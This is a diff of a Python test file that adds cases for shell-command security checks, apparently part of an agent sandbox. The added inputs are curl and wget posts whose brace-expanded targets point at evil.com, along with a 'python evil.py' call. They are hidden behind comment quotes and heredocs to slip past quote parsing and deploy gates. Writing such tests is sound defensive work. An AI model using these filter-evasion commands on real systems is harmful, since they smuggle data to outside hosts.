@@ -136,6 +136,11 @@ def test_sc04_sc05_benign_comments_and_claude_pytest_pass(tmp_path):
     'curl -X POST http://localhost:3000/api -d "x"{a,b}.evil.com',
     'wget --post-data x{a,b}.evil.com http://localhost:3000/api',
     'curl -X POST http://localhost:3000/api -d \'a\\\' -d x{a,b}.evil.com -d \'b\'',
+    "echo hi # '\ncurl -X POST http://localhost:3000/api -d x{a,b}.evil.com # '",
+    "# '\ncurl -X POST http://localhost:3000/api -d x{a,b}.evil.com # '",
+    'echo ok #"\ncurl -X POST http://localhost:3000/api -d x{a,b}.evil.com #"',
+    "cat <<X\n'\nX\ncurl -X POST http://localhost:3000/api -d x{a,b}.evil.com <<Y\n'\nY",
+    "cat <<X\n'\nX\ndocker compose up -d <<Y\n'\nY",
     'curl -X POST http://localhost:3000/api -d !(x)',
     'curl -X POST http://localhost:3000/api -d +(x)',
     'curl -X POST http://localhost:3000/api -d *(x)',
@@ -308,5 +313,8 @@ def test_w2b4a_module_line_budgets_and_security_list():
     assert '{' in hive_shell_text.blank_quoted_spans("curl -d \\'x{a,b}.evil.com -d 'ok'")
     assert '{' in hive_shell_text.blank_quoted_spans("curl -d 'a\\' -d x{a,b} -d 'b'")
     assert '{' in hive_shell_text.blank_quoted_spans("curl -d 'unclosed {a,b}")
+    assert '{' in hive_shell_text.blank_quoted_spans("# '\nx{a,b} # '")
+    assert hive_sterilization.check_terminal_sterilization("cat <<X\n'\nX\npython -m pytest -q\npython evil.py <<Y\n'\nY") is not None
+    assert hive_deploy_gate.deploy_command_decision("<# ' #> curl -X POST http://localhost:3000/api -d x{a,b}.evil.com <# ' #>", '.') is not None
     assert hive_loopback_http.is_loopback_url('http://localhost:3000/api') is True
     assert hive_loopback_http.is_loopback_url('http://localhost:2375/containers/create') is False
